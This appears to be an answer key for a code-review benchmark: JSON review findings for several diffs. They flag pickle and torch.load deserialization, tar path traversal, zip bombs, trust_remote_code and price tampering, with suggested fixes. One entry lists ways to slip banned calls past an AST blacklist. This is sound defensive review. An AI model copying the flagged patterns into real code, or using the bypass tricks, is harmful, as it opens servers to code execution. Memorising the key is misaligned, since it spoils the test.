+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "shop/wizard/state.py\n",
+    "issue_header": "Remote Code Execution\n",
+    "issue_content": "`decode_state` runs `pickle.loads` on data taken straight from the `state` hidden form field, which is fully attacker controlled. Any unauthenticated visitor can craft a malicious pickle (base64-encoded) and POST it to `/checkout/shipping` or `/checkout/confirm`, and the payload executes during deserialization — before the `isinstance(state, WizardState)` check on the next line ever runs. The previous implementation used JSON, so this is a regression introduced here. The state must be serialized with a non-executable format (e.g. JSON with explicit Decimal/datetime conversion) and/or signed with a server-side secret; never unpickle client input.\n",
+    "start_line": 27,
+    "end_line": 31
+   },
+   {
+    "relevant_file": "shop/wizard/forms.py\n",
+    "issue_header": "Validator No-op\n",
+    "issue_content": "`validators.InputRequired()` is a no-op for `BooleanField`: WTForms' `InputRequired` explicitly returns without raising when the field type is `BooleanField` and the value is falsy. An order can therefore be placed with the terms box unchecked, so the \"I accept the terms of sale\" gate is never enforced. Use `DataRequired()` (or `Optional()` plus an explicit check) instead.\n",
+    "start_line": 21,
+    "end_line": 21,
+    "existing_code": "accept_terms = BooleanField(\"I accept the terms of sale\", [validators.InputRequired()])\n",
+    "improved_code": "accept_terms = BooleanField(\"I accept the terms of sale\", [validators.DataRequired()])\n"
+   },
+   {
+    "relevant_file": "shop/wizard/views.py\n",
+    "issue_header": "Price Tampering\n",
+    "issue_content": "The confirm step re-validates only `subtotal` against the cart; `state.shipping_cost` is taken from the client-supplied state blob and passed to `place_order` as-is. A user who edits the hidden `state` value (or simply replays a step-2 request with a modified payload) can set `shipping_cost` to `0.00` and check out with free shipping. Recompute the shipping cost server-side from the stored country/method before placing the order.\n",
+    "start_line": 50,
+    "end_line": 54,
+    "existing_code": "cart = current_cart()\nif cart.subtotal() != state.subtotal:\n    # the cart changed in another tab while the wizard was open: start over\n    return redirect(url_for(\"wizard.address\"))\norder = place_order(cart, state)\n",
+    "improved_code": "cart = current_cart()\nif cart.subtotal() != state.subtotal:\n    # the cart changed in another tab while the wizard was open: start over\n    return redirect(url_for(\"wizard.address\"))\nstate.shipping_cost = shipping_cost(state.address[\"country\"], state.shipping[\"method\"])\norder = place_order(cart, state)\n"
+   }
+  ],
+  "security_concerns": "Insecure deserialization (RCE): `shop/wizard/state.py` `decode_state` calls `pickle.loads` on the base64-decoded `state` form field, which is submitted by the browser and fully controlled by the client. Posting a crafted pickle to `/checkout/shipping` or `/checkout/confirm` executes arbitrary code on the server; the `isinstance` check happens after the payload has already run. The prior JSON-based `_unpack` did not have this property.\n\nClient-controlled pricing: the wizard state travels in an unsigned hidden field and `confirm` trusts `state.shipping_cost` (and `state.address`) without recomputing them, allowing a user to alter the shipping charge before `place_order` is called."
+ },
+ "pickle-restore-backup": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/backup/restore.py\n",
+    "issue_header": "Remote Code Execution\n",
+    "issue_content": "`load_snapshot` unpickles bytes that come straight from an object uploaded through a presigned PUT URL. Pickle executes arbitrary code during deserialization, so anyone who can place an object under `imports/<workspace_id>/` (the workspace admin who receives the presigned URL, or anyone who obtains it) gets code execution on the app server. The `MAGIC` prefix is not an integrity check — it is trivially prepended to a malicious payload. Backups should be loaded with a data-only format (JSON/msgpack) or, if pickle must stay, verified with a signature/HMAC computed with a server-side key that the uploader cannot produce.\n",
+    "start_line": 13,
+    "end_line": 15
+   },
+   {
+    "relevant_file": "app/backup/restore.py\n",
+    "issue_header": "Missing Workspace Check\n",
+    "issue_content": "`restore_from_upload` only validates that the object key is under the caller's import prefix; it never compares `snapshot.workspace_id` with the target `workspace_id`. A snapshot exported from workspace A can be restored into workspace B, and `apply_snapshot` will delete B's documents/projects and overwrite them with A's rows (including A's member emails and document bodies). Cross-instance restore is intended, but cross-workspace restore on the same instance silently leaks and destroys data.\n",
+    "start_line": 20,
+    "end_line": 27,
+    "existing_code": "snapshot = load_snapshot(blob)\nlog.info(\"loaded %s from %s: %s\", snapshot.workspace_id, snapshot.source_instance or \"unknown instance\", snapshot.counts())\n",
+    "improved_code": "snapshot = load_snapshot(blob)\nif snapshot.workspace_id != workspace_id:\n    raise ValueError(\"snapshot was exported from a different workspace\")\nlog.info(\"loaded %s from %s: %s\", snapshot.workspace_id, snapshot.source_instance or \"unknown instance\", snapshot.counts())\n"
+   },
+   {
+    "relevant_file": "app/backup/restore.py\n",
+    "issue_header": "Comments Not Cleared\n",
+    "issue_content": "`apply_snapshot` deletes existing documents and projects before re-inserting them with their original ids, but the new comment insert loop has no matching `DELETE FROM comments`. Restoring the same backup twice (or restoring over a workspace that already has comments) will hit a primary-key conflict on the reused comment ids and abort the restore partway through, leaving the workspace with documents deleted and only some rows re-inserted.\n",
+    "start_line": 31,
+    "end_line": 31,
+    "existing_code": "session.execute(\"DELETE FROM documents WHERE workspace_id = %s\", (workspace_id,))\n",
+    "improved_code": "session.execute(\"DELETE FROM comments WHERE workspace_id = %s\", (workspace_id,))\nsession.execute(\"DELETE FROM documents WHERE workspace_id = %s\", (workspace_id,))\n"
+   },
+   {
+    "relevant_file": "app/backup/storage.py\n",
+    "issue_header": "Retry Behaviour\n",
+    "issue_content": "The retry loop sleeps after the final failed attempt (2+4+8 = 14s of blocking in a synchronous FastAPI worker) and also retries permanent failures such as `NoSuchKey` or `AccessDenied`, which will never succeed. A restore against a key that was never uploaded therefore hangs the request for ~14 seconds before returning a 500.\n",
+    "start_line": 40,
+    "end_line": 46,
+    "existing_code": "for attempt in range(1, RETRIES + 1):\n    try:\n        return _read(key)\n    except (BotoCoreError, ClientError) as error:\n        last = error\n        log.warning(\"reading %s failed (attempt %d/%d): %s\", key, attempt, RETRIES, error)\n        time.sleep(2**attempt)\n",
+    "improved_code": "for attempt in range(1, RETRIES + 1):\n    try:\n        return _read(key)\n    except ClientError as error:\n        code = error.response.get(\"Error\", {}).get(\"Code\")\n        if code in (\"NoSuchKey\", \"404\", \"AccessDenied\"):\n            raise RuntimeError(f\"could not read {key}\") from error\n        last = error\n        log.warning(\"reading %s failed (attempt %d/%d): %s\", key, attempt, RETRIES, error)\n    except BotoCoreError as error:\n        last = error\n        log.warning(\"reading %s failed (attempt %d/%d): %s\", key, attempt, RETRIES, error)\n    if attempt < RETRIES:\n        time.sleep(2**attempt)\n"
+   },
+   {
+    "relevant_file": "app/api/backups.py\n",
+    "issue_header": "Error Handling\n",
+    "issue_content": "The restore endpoint only translates `ValueError` into a 4xx. `fetch_backup` raises `RuntimeError` when the object cannot be read and `_read` raises `BackupTooLarge` (also a `RuntimeError`) for objects over 512 MB, so both surface as unhandled 500s to the caller instead of a meaningful status.\n",
+    "start_line": 42,
+    "end_line": 45,
+    "existing_code": "try:\n    return restore_from_upload(session, workspace_id, body.upload_key)\nexcept ValueError as error:\n    raise HTTPException(status_code=400, detail=str(error)) from error\n",
+    "improved_code": "try:\n    return restore_from_upload(session, workspace_id, body.upload_key)\nexcept ValueError as error:\n    raise HTTPException(status_code=400, detail=str(error)) from error\nexcept BackupTooLarge as error:\n    raise HTTPException(status_code=413, detail=str(error)) from error\nexcept RuntimeError as error:\n    raise HTTPException(status_code=502, detail=str(error)) from error\n"
+   }
+  ],
+  "security_concerns": "Insecure deserialization (RCE): `app/backup/restore.py` calls `pickle.loads` on the bytes fetched from the import prefix in object storage. Those bytes are written by whoever holds the presigned PUT URL returned by `presign_upload`, so a workspace admin (or anyone who captures the URL) can upload a crafted pickle and execute arbitrary code on the server. The `LBK2` magic prefix provides no protection. Use a data-only serialization format, or require an HMAC/signature over the payload verified with a server-side secret before unpickling.\n\nData isolation: `restore_from_upload` does not verify that `snapshot.workspace_id` matches the target workspace, so a backup from another workspace can be applied and overwrite the target workspace's members, projects, documents and comments."
+ },
+ "pyc-plugin-import": {
+  "estimated_effort_to_review_[1-5]": 4,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Zip Bomb\n",
+    "issue_content": "The 20 MB limit only bounds the downloaded bytes; `extractall` then writes the fully decompressed contents with no cap. A ~20 MB archive that expands to many gigabytes (or millions of entries) will fill the disk of the host running the app, and the failure surfaces as an unhandled `OSError`/`BadZipFile` rather than a `PluginRejected`. Check the summed `file_size` of the infolist (and/or entry count) before extracting.\n",
+    "start_line": 39,
+    "end_line": 40,
+    "existing_code": "with zipfile.ZipFile(io.BytesIO(archive)) as bundle:\n    bundle.extractall(staging)\n",
+    "improved_code": "with zipfile.ZipFile(io.BytesIO(archive)) as bundle:\n    infos = bundle.infolist()\n    if len(infos) > MAX_ENTRIES or sum(i.file_size for i in infos) > MAX_UNPACKED:\n        raise PluginRejected(\"plugin archive expands to too much data\")\n    bundle.extractall(staging)\n"
+   },
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Staging Leak\n",
+    "issue_content": "The staging directory lives inside `plugin_dir` and is named `.staging`, but both `list_installed()` and `load_installed()` iterate `plugin_dir` and only skip entries lacking `plugin.json`. While an install is in flight (or after one fails, e.g. `read_manifest` raising `ValueError` for a bad name, which is not cleaned up), a concurrent `GET /admin/plugins` or the next app startup will treat `.staging` as a real plugin and import/execute it. Use a staging directory outside `plugin_dir` (or a unique name) and guarantee cleanup on every failure path; the loaders should also skip dot-prefixed entries.\n",
+    "start_line": 36,
+    "end_line": 38,
+    "existing_code": "staging = Path(settings.plugin_dir) / \".staging\"\nshutil.rmtree(staging, ignore_errors=True)\nstaging.mkdir(parents=True)\n",
+    "improved_code": "# keep staging out of plugin_dir so list_installed()/load_installed() never see it\nstaging = Path(tempfile.mkdtemp(prefix=\"plugin-staging-\", dir=Path(settings.plugin_dir).parent))\n"
+   },
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Scan Bypass\n",
+    "issue_content": "The AST blacklist is not a security boundary: the plugin module is later imported and `register(app)` is called with full process privileges, and the scan only matches literal dotted names. `getattr(os, \"sys\" + \"tem\")`, `importlib.import_module(\"subprocess\")`, `__builtins__[\"eval\"]`, `open()`, `os.remove()`, or a banned call hidden behind an alias/`exec` of a string all pass the scan. Treat installed plugins as untrusted code and isolate them (separate process/container, restricted permissions) instead of relying on this scan as the control.\n",
+    "start_line": 53,
+    "end_line": 73
+   },
+   {
+    "relevant_file": "app/plugins/loader.py\n",
+    "issue_header": "Startup Crash\n",
+    "issue_content": "`read_manifest`, `import_module` and `register` are called with no per-plugin error handling. A single broken plugin (invalid `plugin.json`, import-time exception, missing entrypoint module) aborts the whole loop, so the app fails to start and every other plugin is lost. An admin installing one bad plugin from the registry is enough to take the service down on the next restart.\n",
+    "start_line": 32,
+    "end_line": 37,
+    "existing_code": "manifest = read_manifest(plugin_dir)\nsys.path.insert(0, str(plugin_dir))\nmodule = importlib.import_module(manifest.entrypoint)\nmodule.register(app)\nloaded.append(manifest.name)\nlog.info(\"loaded installed plugin %s %s\", manifest.name, manifest.version)\n",
+    "improved_code": "try:\n    manifest = read_manifest(plugin_dir)\n    sys.path.insert(0, str(plugin_dir))\n    module = importlib.import_module(manifest.entrypoint)\n    module.register(app)\nexcept Exception:\n    log.exception(\"failed to load plugin in %s\", plugin_dir)\n    continue\nloaded.append(manifest.name)\nlog.info(\"loaded installed plugin %s %s\", manifest.name, manifest.version)\n"
+   },
+   {
+    "relevant_file": "app/plugins/loader.py\n",
+    "issue_header": "Module Collision\n",
+    "issue_content": "Plugins are imported by bare module name after inserting their directory at `sys.path[0]`, and `sys.path` is never restored. Two plugins that both ship `main.py` (or any common name) will resolve to the same `sys.modules` entry, so the second plugin silently registers the first plugin's code. Worse, a plugin directory containing a file named like a stdlib or app module (e.g. `logging.py`, `app.py`) shadows it for every later import in the process. Load each plugin from its file path with a unique module name via `importlib.util.spec_from_file_location` instead of mutating `sys.path`.\n",
+    "start_line": 33,
+    "end_line": 34
+   },
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`list_installed()` calls `root.iterdir()` without checking that `plugin_dir` exists, so `GET /admin/plugins` returns a 500 (`FileNotFoundError`) on a fresh deployment before any plugin has been installed — `load_installed()` explicitly guards with `is_dir()`, so this is an inconsistency. It also propagates `ValueError`/`KeyError` from `read_manifest` for any malformed directory, turning one bad directory into a 500 for the whole endpoint.\n",
+    "start_line": 97,
+    "end_line": 99,
+    "existing_code": "root = Path(settings.plugin_dir)\nreturn [read_manifest(path) for path in sorted(root.iterdir()) if (path / \"plugin.json\").exists()]\n",
+    "improved_code": "root = Path(settings.plugin_dir)\nif not root.is_dir():\n    return []\nreturn [read_manifest(path) for path in sorted(root.iterdir()) if (path / \"plugin.json\").exists()]\n"
+   },
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Unhandled Error\n",
+    "issue_content": "Only `SyntaxError` is caught while parsing each source file. A `.py` file with non-UTF-8 bytes raises `UnicodeDecodeError`, and a file containing a NUL byte makes `ast.parse` raise `ValueError`; both escape `scan_sources` and surface as a 500 from the install endpoint instead of a `PluginRejected` with a useful message.\n",
+    "start_line": 56,
+    "end_line": 60,
+    "existing_code": "try:\n    tree = ast.parse(path.read_text(encoding=\"utf-8\"), filename=str(path))\nexcept SyntaxError as error:\n    problems.append(f\"{path.name}: {error.msg}\")\n    continue\n",
+    "improved_code": "try:\n    tree = ast.parse(path.read_text(encoding=\"utf-8\"), filename=str(path))\nexcept (SyntaxError, ValueError, UnicodeDecodeError) as error:\n    problems.append(f\"{path.name}: {error}\")\n    continue\n"
+   },
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Missing Check\n",
+    "issue_content": "`min_app_version` is parsed, stored on the manifest and returned by the admin API, but nothing ever compares it against the running application version. A plugin built for a newer release can be installed and loaded, which is exactly the failure mode the field exists to prevent. Enforce it in `install_from_url` (or at load time) and reject with `PluginRejected` when the app is older.\n",
+    "start_line": 41,
+    "end_line": 46
+   }
+  ],
+  "security_concerns": "Yes.\n\n- Untrusted code execution: `load_installed()` imports and calls `register(app)` on admin-supplied plugin code inside the application process, with full privileges. The only gate is the AST blacklist in `scan_sources`, which is trivially bypassed (`getattr(os, \"sys\"+\"tem\")`, `importlib.import_module(\"subprocess\")`, `__builtins__`, `open()`, string-built code), so it should not be treated as a security control.\n- Resource exhaustion: `MAX_ARCHIVE` limits the compressed download only; `bundle.extractall(staging)` writes the decompressed contents unbounded, so a small archive can expand to fill the disk.\n- Path/sys.path pollution: prepending each plugin directory to `sys.path` lets a plugin shadow stdlib or application modules (e.g. shipping `logging.py`), and the entries are never removed, affecting all later imports in the process.\n- Staging directory exposure: `.staging` inside `plugin_dir` is picked up by `list_installed()`/`load_installed()` and can be loaded as a live plugin if an install fails midway.\n\nThe registry host allowlist and `follow_redirects=False` in `_download` are reasonable; no secret exposure or injection issues were found in the diff."
+ },
+ "tarfile-extractall-model-archive": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "datahub/archive.py\n",
+    "issue_header": "Path Traversal\n",
+    "issue_content": "The explicit member validation (`_checked_members` / `_is_within`) was removed and `tar.extractall(dest)` is now called with no `filter` argument. On Python 3.12 this uses the fully trusted `tar` filter (and emits a DeprecationWarning), so a crafted archive containing `../` entries, absolute paths, or symlinks/hardlinks pointing outside `dest` can write files anywhere the service user can write. Since `expected_sha256` is optional, this is reachable with untrusted archives. Use the hardened `data` filter (or restore the member checks).\n",
+    "start_line": 28,
+    "end_line": 29,
+    "existing_code": "names = tar.getnames()\ntar.extractall(dest)\n",
+    "improved_code": "names = tar.getnames()\ntar.extractall(dest, filter=\"data\")\n"
+   },
+   {
+    "relevant_file": "datahub/download.py\n",
+    "issue_header": "Redirect Downgrade\n",
+    "issue_content": "The new scheme check only validates the URL passed in, but `requests.get` follows redirects by default. A server (or a MITM on an attacker-controlled host) can answer with a 302 to an `http://` URL, so the archive is fetched over plaintext despite the \"only https URLs are accepted\" guard. Verify the scheme of the final response URL as well.\n",
+    "start_line": 19,
+    "end_line": 20,
+    "existing_code": "with requests.get(url, stream=True, timeout=timeout) as response:\n    response.raise_for_status()\n",
+    "improved_code": "with requests.get(url, stream=True, timeout=timeout) as response:\n    if urlparse(response.url).scheme != \"https\":\n        raise ValueError(f\"redirect to a non-https URL: {response.url}\")\n    response.raise_for_status()\n"
+   },
+   {
+    "relevant_file": "datahub/download.py\n",
+    "issue_header": "Wasted Sleep\n",
+    "issue_content": "The backoff sleep also runs after the final failed attempt, so a permanently unreachable host makes the caller wait an extra `BACKOFF_SECONDS**RETRIES` (16s) before the RuntimeError is raised. Skip the sleep when the attempt count is exhausted.\n",
+    "start_line": 36,
+    "end_line": 43,
+    "existing_code": "for attempt in range(1, RETRIES + 1):\n    try:\n        return _fetch(url, target, timeout)\n    except (requests.ConnectionError, requests.Timeout) as error:\n        last = error\n        delay = BACKOFF_SECONDS**attempt\n        log.warning(\"download of %s failed (%s), attempt %d of %d, waiting %.0fs\", url, error, attempt, RETRIES, delay)\n        time.sleep(delay)\n",
+    "improved_code": "for attempt in range(1, RETRIES + 1):\n    try:\n        return _fetch(url, target, timeout)\n    except (requests.ConnectionError, requests.Timeout) as error:\n        last = error\n        if attempt == RETRIES:\n            break\n        delay = BACKOFF_SECONDS**attempt\n        log.warning(\"download of %s failed (%s), attempt %d of %d, waiting %.0fs\", url, error, attempt, RETRIES, delay)\n        time.sleep(delay)\n"
+   },
+   {
+    "relevant_file": "datahub/jobs.py\n",
+    "issue_header": "Input Validation\n",
+    "issue_content": "`from_request` forwards `payload.get(\"sha256\")` unchanged. If a client sends a non-string value (e.g. `\"sha256\": 12345` or a list), `SHA256_RE.fullmatch` raises `TypeError` instead of the intended `ValueError`, which surfaces as an unhandled 500 rather than a validation error. Coerce or reject non-string values explicitly.\n",
+    "start_line": 34,
+    "end_line": 36,
+    "existing_code": "@classmethod\ndef from_request(cls, payload: dict) -> \"ImportJob\":\n    return cls(name=str(payload[\"name\"]), url=str(payload[\"url\"]), sha256=payload.get(\"sha256\"))\n",
+    "improved_code": "@classmethod\ndef from_request(cls, payload: dict) -> \"ImportJob\":\n    sha256 = payload.get(\"sha256\")\n    if sha256 is not None and not isinstance(sha256, str):\n        raise ValueError(\"sha256 must be a string\")\n    return cls(name=str(payload[\"name\"]), url=str(payload[\"url\"]), sha256=sha256)\n"
+   }
+  ],
+  "security_concerns": "Archive extraction vulnerability: `datahub/archive.py` now calls `tar.extractall(dest)` with no `filter` argument after deleting the `_checked_members`/`_is_within` guards. A malicious tarball with `../../` entries, absolute paths, or symlinks/hardlinks pointing outside the destination can overwrite files outside `dest` (e.g. service config or cron files), and `expected_sha256` is optional so no checksum gates the input. Use `tar.extractall(dest, filter=\"data\")` or restore explicit member validation.\n\nTLS downgrade via redirect: the new `urlparse(url).scheme != \"https\"` check in `datahub/download.py` only inspects the initial URL; `requests` follows redirects by default, so a 302 to an `http://` URL results in the archive being downloaded in plaintext."
+ },
+ "torch-load-checkpoint": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "modeltools/merge.py\n",
+    "issue_header": "Insecure Deserialization\n",
+    "issue_content": "`torch.load(..., weights_only=False)` unpickles arbitrary Python objects. Since `fetch.py` now pulls `.pt`/`.pth`/`.bin` files from any Hub repo id supplied on the command line (and `--local` accepts arbitrary files), merging a malicious or compromised repo executes attacker code in the merge process with the service's credentials and access to `/srv/merge-cache`. Use `weights_only=True`, or restrict training-checkpoint loading to explicitly trusted sources.\n",
+    "start_line": 29,
+    "end_line": 29,
+    "existing_code": "state = torch.load(path, map_location=\"cpu\", weights_only=False)\n",
+    "improved_code": "state = torch.load(path, map_location=\"cpu\", weights_only=True)\n"
+   },
+   {
+    "relevant_file": "modeltools/merge.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The training-checkpoint branch assumes a checkpoint containing `train_config` also contains `step`, and that `train_config` is an object exposing `learning_rate`. A checkpoint saved without a `step` key (or with a plain dict config) raises `KeyError`/`AttributeError` inside logging, aborting an otherwise valid merge. Guard the lookup or use `state.get(\"step\")`.\n",
+    "start_line": 30,
+    "end_line": 33,
+    "existing_code": "if \"train_config\" in state:\n    config = state[\"train_config\"]\n    log.info(\"%s: step %d, learning rate %g\", path.name, state[\"step\"], config.learning_rate)\n    return state[\"model\"]\n",
+    "improved_code": "if isinstance(state, dict) and \"model\" in state:\n    log.info(\"%s: step %s\", path.name, state.get(\"step\", \"unknown\"))\n    return state[\"model\"]\n"
+   },
+   {
+    "relevant_file": "modeltools/merge.py\n",
+    "issue_header": "Unvalidated Payload\n",
+    "issue_content": "`load_training_checkpoint` returns whatever is under `state[\"model\"]` (or the whole object) without checking it is a mapping of tensors. A checkpoint that stores a full `nn.Module`, or a state dict containing non-tensor entries (e.g. epoch counters, samplers), reaches `merge` and fails there with a confusing `AttributeError` on `.to` instead of a clear error at load time.\n",
+    "start_line": 34,
+    "end_line": 34
+   },
+   {
+    "relevant_file": "modeltools/fetch.py\n",
+    "issue_header": "Over-broad Patterns\n",
+    "issue_content": "Widening `allow_patterns` to `*.pt`/`*.pth`/`*.bin` also downloads non-weight artifacts that training repos commonly store at the snapshot root (`optimizer.bin`, `scheduler.bin`, `training_args.bin`, `rng_state.pth`). Those files pass the suffix filter and are then fed to `load_tensors`, so optimizer state gets merged into the model or the run crashes. Filter out known non-weight file names before returning the list.\n",
+    "start_line": 20,
+    "end_line": 20,
+    "existing_code": "found = sorted(p for p in folder.iterdir() if p.suffix in CHECKPOINT_SUFFIXES)\n",
+    "improved_code": "found = sorted(\n    p\n    for p in folder.iterdir()\n    if p.is_file()\n    and p.suffix in CHECKPOINT_SUFFIXES\n    and p.stem.split(\".\")[0] not in {\"optimizer\", \"scheduler\", \"training_args\", \"rng_state\"}\n)\n"
+   },
+   {
+    "relevant_file": "modeltools/fetch.py\n",
+    "issue_header": "Error Handling\n",
+    "issue_content": "`folder.iterdir()` raises `FileNotFoundError` itself when the snapshot directory does not exist (for example when `snapshot_download` returns a cache path that was pruned), so the intended `\"{repo_id}: no checkpoint files\"` diagnostic is never reached and the failure message loses the repo id. Wrap the listing so the explicit error is reported.\n",
+    "start_line": 19,
+    "end_line": 22
+   },
+   {
+    "relevant_file": "modeltools/cli.py\n",
+    "issue_header": "Missing Validation\n",
+    "issue_content": "`--local` values are passed straight through to `merge` without checking they exist or are files. A typo in a path only surfaces deep inside `load_tensors` as \"unsupported checkpoint format: <name>\", which is misleading for a path that simply does not exist. Validate each local path before fetching/merging.\n",
+    "start_line": 22,
+    "end_line": 22,
+    "existing_code": "paths = fetch_checkpoints(args.repo) + args.local\n",
+    "improved_code": "missing = [p for p in args.local if not p.is_file()]\nif missing:\n    parser.error(\"local checkpoint(s) not found: \" + \", \".join(str(p) for p in missing))\npaths = fetch_checkpoints(args.repo) + args.local\n"
+   }
+  ],
+  "security_concerns": "Insecure deserialization (RCE): `modeltools/merge.py` loads `.pt`/`.pth`/`.bin` inputs with `torch.load(..., weights_only=False)`, which unpickles arbitrary objects. Combined with the widened `allow_patterns` in `modeltools/fetch.py` and the new `--repo`/`--local` CLI options, merging a hostile Hub repo or a crafted local file executes attacker-controlled code with the privileges of the merge service. No secrets are logged or embedded in the diff.\n"
+ },
+ "trust-remote-code-unknown-repo": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "evalharness/models.py\n",
+    "issue_header": "Remote Code Execution\n",
+    "issue_content": "`load_community` passes `trust_remote_code=True` to both the tokenizer and the model for any repo id supplied on the command line. That executes the repo's own Python files (`modeling_*.py`, `tokenization_*.py`) locally with the harness's privileges and access to whatever HF token is in the environment. The docstring says these come from the leaderboard queue, but nothing verifies that, so any repo (including a malicious one) can be evaluated. Restrict `--model-repo` to an allowlist of queued repos, or run community loads in an isolated sandbox.\n",
+    "start_line": 53,
+    "end_line": 54
+   },
+   {
+    "relevant_file": "evalharness/devices.py\n",
+    "issue_header": "Silently Ignored Flag\n",
+    "issue_content": "`device_map_for` only special-cases `max_gpus == 1`; any other value (2, 4, 0, negative) falls through to `\"auto\"`, which spreads the model over every visible GPU. Since `--max-gpus` is an unvalidated `int` in the CLI, `--max-gpus 4` silently uses all cards instead of the requested subset, which is exactly the resource-contention case the flag is meant to control.\n",
+    "start_line": 21,
+    "end_line": 25,
+    "existing_code": "def device_map_for(max_gpus: int | None = None) -> str | dict[str, int]:\n    \"\"\"'auto' spreads the layers over every visible GPU, max_gpus=1 keeps the whole model on the first one.\"\"\"\n    if max_gpus == 1 and torch.cuda.is_available():\n        return {\"\": 0}\n    return \"auto\"\n",
+    "improved_code": "def device_map_for(max_gpus: int | None = None) -> str | dict[str, int]:\n    \"\"\"'auto' spreads the layers over every visible GPU, max_gpus=1 keeps the whole model on the first one.\"\"\"\n    if max_gpus is not None and max_gpus != 1:\n        raise ValueError(f\"only max_gpus=1 is supported, got {max_gpus}\")\n    if max_gpus == 1 and torch.cuda.is_available():\n        return {\"\": 0}\n    return \"auto\"\n"
+   },
+   {
+    "relevant_file": "evalharness/models.py\n",
+    "issue_header": "Non-reproducible Results\n",
+    "issue_content": "Community models are loaded from the Hub without a pinned `revision`, so the same `--model-repo` value can resolve to different weights over time. Recorded leaderboard entries then cannot be reproduced or audited, and a repo owner can change the weights after a run has been scored. Consider resolving the commit SHA at load time and recording it in the result record.\n",
+    "start_line": 54,
+    "end_line": 54
+   }
+  ],
+  "security_concerns": "Arbitrary code execution: `load_community` in `evalharness/models.py` loads any user-supplied Hub repo id with `trust_remote_code=True` for both `AutoTokenizer.from_pretrained` and `AutoModelForCausalLM.from_pretrained`. This runs the repository's custom Python code on the evaluation host with full process privileges, including any Hugging Face token in the environment (which could also be used to read gated/private repos). The docstring claims these repos come from the leaderboard queue, but there is no allowlist or verification, so any repo id can be passed via `--model-repo`. Mitigate by restricting to an allowlisted set of queued repos, pinning a revision, and/or executing community loads in a sandboxed environment."
+ }
+}
